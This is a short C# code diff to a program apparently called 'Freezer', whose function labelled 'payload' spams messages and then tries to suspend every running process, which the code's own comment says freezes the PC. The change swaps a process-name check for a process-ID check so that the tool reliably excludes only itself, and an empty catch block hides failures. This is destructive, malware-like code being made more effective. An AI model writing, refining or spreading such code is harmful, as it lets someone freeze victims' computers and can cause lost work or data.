@@ -25,6 +25,7 @@ namespace Freezer
         // Message Spam + Freezing payload
         static void payload()
         {
+			int freezer_pid = Process.GetCurrentProcess().Id;
             Random rand = new Random();
 
             // Spam 50-128 messages.
@@ -40,7 +41,7 @@ namespace Freezer
                 foreach (Process p in Process.GetProcesses())
                 {
                     // This is the point where the PC freezes
-                    if (p.ProcessName != "Freezer")
+                    if (p.Id != freezer_pid)
                     {
                         try { FreezeProcess(p); } catch { } // Attempts to suspend processes. The catch hides errors.
                     }
